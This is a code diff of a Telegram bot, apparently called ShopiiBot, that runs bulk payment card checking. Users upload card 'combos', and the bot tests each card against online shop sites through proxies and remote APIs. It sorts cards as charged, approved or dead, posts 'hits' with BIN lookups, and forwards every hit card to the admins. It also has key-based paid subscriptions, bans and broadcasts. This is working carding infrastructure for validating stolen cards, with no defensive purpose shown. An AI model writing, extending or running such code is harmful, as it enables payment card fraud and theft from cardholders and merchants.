-                              reply_markup=types.InlineKeyboardMarkup().add(
-                                  types.InlineKeyboardButton("❌ Cancel", callback_data="menu_site")))
-    elif data == "site_list":
-        if SITES:
-            preview = "\n".join([f"{i+1}. `{s}`" for i, s in enumerate(SITES[:50])])
-            extra = f"\n… +{len(SITES)-50}" if len(SITES) > 50 else ""
-            text = f"📜 **Sites** ({len(SITES)}):\n\n{preview}{extra}"
-        else: text = "❌ Empty."
-        bot.edit_message_text(text, call.message.chat.id, call.message.message_id,
-                              reply_markup=site_menu(), parse_mode='Markdown')
-    elif data == "site_clear":
-        SITES = []; save_json(SITE_FILE, SITES)
-        bot.answer_callback_query(call.id, "✅ Cleared")
-        bot.edit_message_text("🏪 **Sites** `0`",
-                              call.message.chat.id, call.message.message_id,
-                              reply_markup=site_menu(), parse_mode='Markdown')
-    elif data == "site_scrape":
-        bot.answer_callback_query(call.id, "🕷️ Scraping…")
-        threading.Thread(target=scrape_sites_thread, args=(call.message,), daemon=True).start()
-    elif data == "menu_proxy":
-        bot.edit_message_text(f"🌐 **Proxies** `{len(PROXIES)}`",
-                              call.message.chat.id, call.message.message_id,
-                              reply_markup=proxy_menu(), parse_mode='Markdown')
-    elif data == "proxy_upload":
-        user_states[uid] = "awaiting_proxy_file"
-        bot.edit_message_text("📤 Send `.txt` file",
-                              call.message.chat.id, call.message.message_id,
-                              reply_markup=types.InlineKeyboardMarkup().add(
-                                  types.InlineKeyboardButton("❌ Cancel", callback_data="menu_proxy")))
-    elif data == "proxy_clear":
-        PROXIES = []; save_json(PROXY_FILE, PROXIES)
-        bot.answer_callback_query(call.id, "✅ Cleared")
-        bot.edit_message_text("🌐 **Proxies** `0`",
-                              call.message.chat.id, call.message.message_id,
-                              reply_markup=proxy_menu(), parse_mode='Markdown')
-    elif data == "proxy_check":
-        if not PROXIES:
-            bot.answer_callback_query(call.id, "❌ None."); return
-        bot.answer_callback_query(call.id, "🔍 Checking…")
-        threading.Thread(target=proxy_check_thread, args=(call.message, list(PROXIES)), daemon=True).start()
-    elif data == "proxy_scrape":
-        bot.answer_callback_query(call.id, "🕷️ Scraping…")
-        threading.Thread(target=scrape_proxies_thread, args=(call.message,), daemon=True).start()
-    elif data.startswith("pscrape_"):
-        n = int(data.replace("pscrape_", ""))
-        stash = pending_scrape.get(call.message.chat.id)
-        if not stash:
-            bot.answer_callback_query(call.id, "❌ Expired."); return
-        bot.answer_callback_query(call.id, f"⚡ Checking {n}…")
-        threading.Thread(target=fast_check_and_save,
-                         args=(call.message, stash["raw"], n), daemon=True).start()
-    elif data == "menu_api":
-        bot.edit_message_text(f"⚙️ **APIs** `{len(API_BASES)}`\n\n⚠️ Each API = 1 worker.",
-                              call.message.chat.id, call.message.message_id,
-                              reply_markup=api_menu(), parse_mode='Markdown')
-    elif data == "api_add":
-        user_states[uid] = "awaiting_api"
-        bot.edit_message_text("➕ Send API URL",
-                              call.message.chat.id, call.message.message_id,
-                              reply_markup=types.InlineKeyboardMarkup().add(
-                                  types.InlineKeyboardButton("❌ Cancel", callback_data="menu_api")))
-    elif data == "api_list":
-        text = "📜 **APIs:**\n\n" + "\n".join([f"{i+1}. `{a}`" for i, a in enumerate(API_BASES)]) if API_BASES else "❌ Empty."
-        bot.edit_message_text(text, call.message.chat.id, call.message.message_id,
-                              reply_markup=api_menu(), parse_mode='Markdown')
-    elif data == "menu_stats":
-        bot.edit_message_text(
-            f"📊 **Stats**\n\n⚙️ APIs: `{len(API_BASES)}`\n🌐 Proxies: `{len(PROXIES)}`\n"
-            f"🏪 Sites: `{len(SITES)}`\n👥 Users: `{len(USERS)}`\n🔑 Keys: `{len(KEYS)}`",
-            call.message.chat.id, call.message.message_id,
-            reply_markup=main_menu(), parse_mode='Markdown')
-    elif data.startswith("start_np_") or data.startswith("start_p_"):
-        is_proxy = data.startswith("start_p_")
-        msg_id = int(data.replace("start_np_", "").replace("start_p_", ""))
-        file_id = pending_files.get(msg_id)
-        if not file_id:
-            bot.answer_callback_query(call.id, "❌ Expired."); return
-        bot.answer_callback_query(call.id, "🚀 Starting…")
-        bot.edit_message_reply_markup(call.message.chat.id, call.message.message_id, reply_markup=None)
-        threading.Thread(target=start_bulk_by_id,
-                         args=(call.message, file_id, is_proxy, uid), daemon=True).start()
-
-# ==================== FILE HANDLERS ====================
-def process_bulk_file(doc_message, reply_msg=None):
-    doc = doc_message.document
-    if doc.file_size > 20 * 1024 * 1024:
-        bot.reply_to(reply_msg or doc_message, "❌ File too large (20MB max)."); return
-    pending_files[doc_message.message_id] = doc.file_id
-    markup = types.InlineKeyboardMarkup(row_width=2)
-    markup.add(
-        types.InlineKeyboardButton("🚀 No Proxy", callback_data=f"start_np_{doc_message.message_id}"),
-        types.InlineKeyboardButton("🌐 With Proxy", callback_data=f"start_p_{doc_message.message_id}")
-    )
-    bot.reply_to(reply_msg or doc_message,
-                 f"📁 **File detected!**\n👷 Workers: `{min(len(API_BASES), 9999)}` (one per API)\nChoose mode:",
-                 reply_markup=markup, parse_mode='Markdown')
-
-@bot.message_handler(content_types=['document'])
-def handle_document(message):
-    uid = message.from_user.id
-    track_user(uid)
-    if message.caption and message.caption.startswith('/chk'):
-        process_bulk_file(message); return
-    if not is_admin(uid): return
-    if user_states.get(uid) in ("awaiting_site_file", "awaiting_site"):
-        user_states[uid] = None
-        msg = bot.reply_to(message, "⏳ Parsing…")
+        # ── bulk ──────────────────────────────────────────────────────────────
         try:
-            fi = bot.get_file(message.document.file_id)
-            content = bot.download_file(fi.file_path).decode('utf-8', errors='ignore')
-            added = 0
-            for line in content.splitlines():
-                s = line.strip().lower()
-                if s and s not in SITES: SITES.append(s); added += 1
-            save_json(SITE_FILE, SITES)
-            bot.edit_message_text(f"✅ Added `{added}` sites. Total: `{len(SITES)}`",
-                                  msg.chat.id, msg.message_id, reply_markup=site_menu(), parse_mode='Markdown')
-        except Exception as e:
-            bot.edit_message_text(f"❌ {e}", msg.chat.id, msg.message_id)
-        return
-    if user_states.get(uid) == "awaiting_proxy_file":
-        user_states[uid] = None
-        msg = bot.reply_to(message, "⏳ Parsing…")
+            await msg.edit_text("⏳ Bulk check starting…")
+        except Exception:
+            pass
+        db_session_init(uid, msg.chat_id, msg.message_id)
+        last_cc = last_resp = "—"
+        last_price = "—"
+        last_site  = site
+        sem         = asyncio.Semaphore(MAX_THREADS)
+        update_lock = asyncio.Lock()
+
+        async def _update_dash(done, cur_site=""):
+            s = db_session_get(uid)
+            if not s: return
+            text = build_dashboard(
+                uname, uid, total, done,
+                s["approved"], s["charged"], s["dead"], s["errors"],
+                last_cc, last_resp, last_price, s["start_ts"],
+                current_site=cur_site or last_site,
+            )
+            try: await msg.edit_text(text, parse_mode=ParseMode.HTML)
+            except Exception: pass
+
+        async def _check_one(card, idx):
+            nonlocal last_cc, last_resp, last_price, last_site
+            card_site = await next_site() or site
+            async with sem:
+                result = await call_api(card, card_site, proxy)
+            kind = classify(result)
+            num  = card.split("|")[0]
+            async with update_lock:
+                last_cc    = card
+                last_resp  = result.get("Response", "?")
+                last_price = f"{result.get('Price','?')} {result.get('Currency','USD')}$"
+                last_site  = card_site
+                if kind == "charged":
+                    db_session_tick(uid, "charged")
+                    db_session_tick_no_checked(uid, "approved")
+                elif kind == "approved":
+                    db_session_tick(uid, "approved")
+                elif kind == "error":
+                    db_session_tick(uid, "errors")
+                else:
+                    db_session_tick(uid, "dead")
+                if idx % 5 == 0 or kind in ("charged", "approved"):
+                    await _update_dash(idx + 1, card_site)
+            if kind in ("charged", "approved"):
+                bin_info = await lookup_bin(num)
+                hit = build_hit_msg(uname, uid, card, result, kind, bin_info)
+                await msg.reply_text(hit, parse_mode=ParseMode.HTML)
+                # ── forward hit to every admin ────────────────────────────
+                await forward_hit_to_admin(
+                    ctx.bot, uname, uid, card, result, kind, bin_info, raw_txt
+                )
+
+        tasks = [asyncio.create_task(_check_one(c, i)) for i, c in enumerate(cards)]
+        await asyncio.gather(*tasks)
+
+        db_session_close(uid)
+        s = db_session_get(uid)
+        final = build_dashboard(
+            uname, uid, total, total,
+            s["approved"] if s else 0,
+            s["charged"]  if s else 0,
+            s["dead"]     if s else 0,
+            s["errors"]   if s else 0,
+            last_cc, last_resp, last_price,
+            s["start_ts"] if s else int(time.time()),
+            current_site=last_site,
+        )
+        try: await msg.edit_text(final, parse_mode=ParseMode.HTML)
+        except Exception: pass
+
+# ─── ADMIN: /genkey ───────────────────────────────────────────────────────────
+@admin_only
+async def cmd_genkey(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    uid  = update.effective_user.id
+    args = ctx.args or []
+    if len(args) < 3:
+        await update.message.reply_text(
+            "Usage: /genkey [plan] [days] [max_users] [qty=1]\n"
+            "Example: /genkey premium 50 1 3"
+        ); return
+    plan  = args[0].lower()
+    days  = int(args[1])
+    max_u = int(args[2])
+    qty   = int(args[3]) if len(args) > 3 else 1
+    keys  = []
+    for i in range(qty):
+        k = gen_key(plan, days, max_u, i)
+        db_save_key(k, plan, days, max_u, uid)
+        keys.append(k)
+    keys_txt = "\n".join(f"{i+1}. <code>{k}</code>" for i, k in enumerate(keys))
+    await update.message.reply_text(
+        f"🔑 <b>Keys Generated</b>\n"
+        f"Plan: {plan.title()}  •  {days}d  •  {max_u}U  •  qty {qty}\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"{keys_txt}\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"💡 Redeem: /redeem KEY",
+        parse_mode=ParseMode.HTML,
+    )
+
+# ─── ADMIN: /adduser ──────────────────────────────────────────────────────────
+@admin_only
+async def cmd_adduser(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    args = ctx.args or []
+    if len(args) < 3:
+        await update.message.reply_text("Usage: /adduser [uid] [plan] [days]"); return
+    target = int(args[0]); plan = args[1]; days = int(args[2])
+    db_upsert_user(target, "")
+    db_set_plan(target, plan, days)
+    await update.message.reply_text(
+        f"✅ User <code>{target}</code> → {plan} for {days}d",
+        parse_mode=ParseMode.HTML,
+    )
+
+# ─── ADMIN: /ban ──────────────────────────────────────────────────────────────
+@admin_only
+async def cmd_ban(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    if not ctx.args:
+        await update.message.reply_text("Usage: /ban [uid]"); return
+    target = int(ctx.args[0])
+    with db_conn() as c:
+        c.execute("UPDATE users SET plan='banned',expires=0 WHERE uid=?", (target,))
+    await update.message.reply_text(f"🔨 Banned <code>{target}</code>", parse_mode=ParseMode.HTML)
+
+# ─── ADMIN: /unban ────────────────────────────────────────────────────────────
+@admin_only
+async def cmd_unban(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    if not ctx.args:
+        await update.message.reply_text("Usage: /unban [uid]"); return
+    target = int(ctx.args[0])
+    with db_conn() as c:
+        c.execute("UPDATE users SET plan='free' WHERE uid=?", (target,))
+    await update.message.reply_text(f"✅ Unbanned <code>{target}</code>", parse_mode=ParseMode.HTML)
+
+# ─── ADMIN: /users ────────────────────────────────────────────────────────────
+@admin_only
+async def cmd_users(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    with db_conn() as c:
+        rows = c.execute(
+            "SELECT uid,username,plan,expires FROM users ORDER BY created DESC LIMIT 30"
+        ).fetchall()
+    if not rows:
+        await update.message.reply_text("No users yet."); return
+    now   = int(time.time())
+    lines = []
+    for r in rows:
+        exp = ""
+        if r["expires"]:
+            rem = r["expires"] - now
+            exp = f" ({rem//86400}d left)" if rem > 0 else " (expired)"
+        lines.append(f"<code>{r['uid']}</code> @{r['username']} [{r['plan']}{exp}]")
+    await update.message.reply_text(
+        f"👥 <b>Users ({len(rows)})</b>\n" + "\n".join(lines),
+        parse_mode=ParseMode.HTML,
+    )
+
+# ─── ADMIN: /keys ─────────────────────────────────────────────────────────────
+@admin_only
+async def cmd_keys(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    with db_conn() as c:
+        rows = c.execute("SELECT * FROM keys ORDER BY created DESC LIMIT 20").fetchall()
+    if not rows:
+        await update.message.reply_text("No keys."); return
+    lines = []
+    for r in rows:
+        lines.append(f"<code>{r['key']}</code>  {r['plan']} {r['days']}d  [{r['used']}/{r['max_users']}]")
+    await update.message.reply_text(
+        f"🔑 <b>Keys ({len(rows)})</b>\n" + "\n".join(lines),
+        parse_mode=ParseMode.HTML,
+    )
+
+# ─── ADMIN: /broadcast ────────────────────────────────────────────────────────
+@admin_only
+async def cmd_broadcast(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    if not update.message.reply_to_message:
+        await update.message.reply_text("Reply to a message to broadcast."); return
+    with db_conn() as c:
+        uids = [r["uid"] for r in c.execute("SELECT uid FROM users").fetchall()]
+    text = update.message.reply_to_message.text or ""
+    ok = fail = 0
+    for uid in uids:
         try:
-            fi = bot.get_file(message.document.file_id)
-            content = bot.download_file(fi.file_path).decode('utf-8', errors='ignore')
-            added = 0
-            for line in content.splitlines():
-                p = line.strip()
-                if p and p not in PROXIES: PROXIES.append(p); added += 1
-            save_json(PROXY_FILE, PROXIES)
-            bot.edit_message_text(f"✅ Added `{added}` proxies. Total: `{len(PROXIES)}`",
-                                  msg.chat.id, msg.message_id, reply_markup=proxy_menu(), parse_mode='Markdown')
-        except Exception as e:
-            bot.edit_message_text(f"❌ {e}", msg.chat.id, msg.message_id)
-        return
+            await ctx.bot.send_message(uid, text, parse_mode=ParseMode.HTML)
+            ok += 1
+        except Exception:
+            fail += 1
+        await asyncio.sleep(0.05)
+    await update.message.reply_text(f"📢 Broadcast done. Sent: {ok}  Failed: {fail}")
 
-@bot.message_handler(func=lambda m: is_admin(m.from_user.id) and user_states.get(m.from_user.id) == "awaiting_site")
-def handle_site_input(message):
-    user_states[message.from_user.id] = None
-    url = message.text.strip().lower()
-    if url and url not in SITES:
-        SITES.append(url); save_json(SITE_FILE, SITES)
-        bot.reply_to(message, f"✅ Added `{url}`.", reply_markup=site_menu(), parse_mode='Markdown')
+# ─── /status ──────────────────────────────────────────────────────────────────
+async def cmd_status(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    uid   = update.effective_user.id
+    uname = update.effective_user.username or str(uid)
+    db_upsert_user(uid, uname)
+    with db_conn() as c:
+        total_users   = c.execute("SELECT COUNT(*) FROM users").fetchone()[0]
+        prem_users    = c.execute("SELECT COUNT(*) FROM users WHERE plan='premium' AND expires>?", (int(time.time()),)).fetchone()[0]
+        total_sites   = c.execute("SELECT COUNT(*) FROM sites").fetchone()[0]
+        total_proxies = c.execute("SELECT COUNT(*) FROM proxies").fetchone()[0]
+        total_keys    = c.execute("SELECT COUNT(*) FROM keys").fetchone()[0]
+    await update.message.reply_text(
+        f"📊 <b>Bot Status</b>\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"👥 Users: <code>{total_users}</code>  💎 Premium: <code>{prem_users}</code>\n"
+        f"🔗 Sites: <code>{total_sites}</code>  🔄 pool: <code>{len(_site_pool)}</code>\n"
+        f"🌐 Proxies: <code>{total_proxies}</code>\n"
+        f"🔑 Keys: <code>{total_keys}</code>\n"
+        f"🖥 APIs: <code>{len(APIS)}</code>\n"
+        f"⏱ {ist_now()}",
+        parse_mode=ParseMode.HTML,
+    )
 
-@bot.message_handler(func=lambda m: is_admin(m.from_user.id) and user_states.get(m.from_user.id) == "awaiting_api")
-def handle_api_input(message):
-    user_states[message.from_user.id] = None
-    url = message.text.strip()
-    if not url.startswith("http"): url = "https://" + url
-    if url not in API_BASES:
-        API_BASES.append(url); API_BASES = list(dict.fromkeys(API_BASES))
-        save_json(API_FILE, API_BASES)
-        bot.reply_to(message, f"✅ API added!\n⚙️ Total APIs: `{len(API_BASES)}` workers", reply_markup=api_menu(), parse_mode='Markdown')
+# ─── /admin shortcut ──────────────────────────────────────────────────────────
+@admin_only
+async def cmd_admin(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    uid = update.effective_user.id
+    kb = [
+        [InlineKeyboardButton("👥 Users",      callback_data="admin_users"),
+         InlineKeyboardButton("🔑 Keys",       callback_data="admin_keys")],
+        [InlineKeyboardButton("🌐 Proxies",    callback_data="admin_proxies"),
+         InlineKeyboardButton("🔗 Sites",      callback_data="admin_sites")],
+        [InlineKeyboardButton("📊 Stats",      callback_data="admin_stats"),
+         InlineKeyboardButton("📢 Broadcast",  callback_data="admin_bc_info")],
+        [InlineKeyboardButton("➕ Add User",   callback_data="admin_adduser_info"),
+         InlineKeyboardButton("🔨 Ban",        callback_data="admin_ban_info")],
+        [InlineKeyboardButton("🔑 Gen Key",    callback_data="admin_genkey_info")],
+    ]
+    await update.message.reply_text(
+        f"👑 <b>Admin Panel</b> — {BOT_NAME}",
+        parse_mode=ParseMode.HTML,
+        reply_markup=InlineKeyboardMarkup(kb),
+    )
 
-# ==================== CHECK COMMANDS ====================
-@bot.message_handler(commands=['chk'])
-def handle_chk(message):
-    uid = message.from_user.id
-    track_user(uid)
-    if not is_admin(uid):
-        ok, _ = is_premium(uid)
-        if not ok:
-            bot.reply_to(message,
-                "🚫 **Premium required**\n\nRedeem: `/redeem YOUR-KEY`",
-                parse_mode='Markdown'); return
-    if not API_BASES:
-        bot.reply_to(message, "❌ No APIs configured."); return
-    if message.reply_to_message and message.reply_to_message.document:
-        process_bulk_file(message.reply_to_message, reply_msg=message); return
-    parts = message.text.split(maxsplit=1)
-    if len(parts) < 2: return
-    combos = parse_combos(parts[1])
-    if not combos: return
-    threading.Thread(target=single_check_thread, args=(message, combos[0]), daemon=True).start()
-
-def start_bulk_by_id(msg, file_id, use_proxy, owner_uid):
+# ─── STARTUP: auto-detect bot name + admin name ───────────────────────────────
+async def on_startup(app):
+    global BOT_NAME, OWNER_NAME
     try:
-        fi = bot.get_file(file_id)
-        content = bot.download_file(fi.file_path).decode('utf-8', errors='ignore')
-        combos = parse_combos(content)
-        if not combos:
-            bot.edit_message_text("❌ No combos found.", chat_id=msg.chat.id, message_id=msg.message_id); return
-        mode_str = "With Proxy" if use_proxy else "No Proxy"
-        workers = min(len(API_BASES), len(combos))
-        bot.edit_message_text(
-            f"🚀 **Starting** — {mode_str}\n\n"
-            f"📦 Combos: `{len(combos):,}`\n"
-            f"👷 Workers: `{workers}` (1 per API)\n"
-            f"⚙️ APIs: `{len(API_BASES)}`",
-            chat_id=msg.chat.id, message_id=msg.message_id, parse_mode='Markdown')
-        process_bulk_thread(msg, combos, use_proxy, owner_uid)
+        me = await app.bot.get_me()
+        if not BOT_NAME:
+            BOT_NAME = f"@{me.username}" if me.username else me.first_name
+        log.info(f"Bot detected: {BOT_NAME}")
     except Exception as e:
-        bot.edit_message_text(f"❌ Error: {e}", chat_id=msg.chat.id, message_id=msg.message_id)
+        log.warning(f"Could not get bot info: {e}")
+        if not BOT_NAME:
+            BOT_NAME = "ShopiiBot"
+
+    if ADMIN_IDS and not OWNER_NAME:
+        try:
+            admin_user = await app.bot.get_chat(ADMIN_IDS[0])
+            OWNER_NAME = f"@{admin_user.username}" if admin_user.username else admin_user.first_name
+            log.info(f"Admin detected: {OWNER_NAME}")
+        except Exception as e:
+            log.warning(f"Could not get admin info: {e}")
+            OWNER_NAME = "Admin"
+
+    # set commands
+    try:
+        await app.bot.set_my_commands([
+            BotCommand("start",     "Start the bot"),
+            BotCommand("chk",       "Check card(s)"),
+            BotCommand("redeem",    "Redeem a key"),
+            BotCommand("sites",     "List sites"),
+            BotCommand("status",    "Bot status"),
+            BotCommand("admin",     "Admin panel"),
+        ])
+    except Exception:
+        pass
+
+# ─── MAIN ─────────────────────────────────────────────────────────────────────
+def main():
+    app = Application.builder().token(BOT_TOKEN).build()
+
+    app.add_handler(CommandHandler("start",     cmd_start))
+    app.add_handler(CommandHandler("help",      cmd_start))
+    app.add_handler(CommandHandler("redeem",    cmd_redeem))
+    app.add_handler(CommandHandler("chk",       cmd_chk))
+    app.add_handler(CommandHandler("addsite",   cmd_addsite))
+    app.add_handler(CommandHandler("sites",     cmd_sites))
+    app.add_handler(CommandHandler("delsite",   cmd_delsite))
+    app.add_handler(CommandHandler("addpxy",    cmd_addpxy))
+    app.add_handler(CommandHandler("delpxy",    cmd_delpxy))
+    app.add_handler(CommandHandler("proxies",   cmd_proxies))
+    app.add_handler(CommandHandler("genkey",    cmd_genkey))
+    app.add_handler(CommandHandler("adduser",   cmd_adduser))
+    app.add_handler(CommandHandler("ban",       cmd_ban))
+    app.add_handler(CommandHandler("unban",     cmd_unban))
+    app.add_handler(CommandHandler("users",     cmd_users))
+    app.add_handler(CommandHandler("keys",      cmd_keys))
+    app.add_handler(CommandHandler("broadcast", cmd_broadcast))
+    app.add_handler(CommandHandler("status",    cmd_status))
+    app.add_handler(CommandHandler("admin",     cmd_admin))
+    app.add_handler(CallbackQueryHandler(handle_callback))
+
+    app.post_init = on_startup
+
+    log.info(f"Bot starting — {len(APIS)} APIs — admin IDs: {ADMIN_IDS}")
+    app.run_polling(allowed_updates=Update.ALL_TYPES)
 
 if __name__ == "__main__":
-    print(f"Starting Bot... APIs loaded: {len(API_BASES)}")
-    bot.infinity_polling()
+    main()
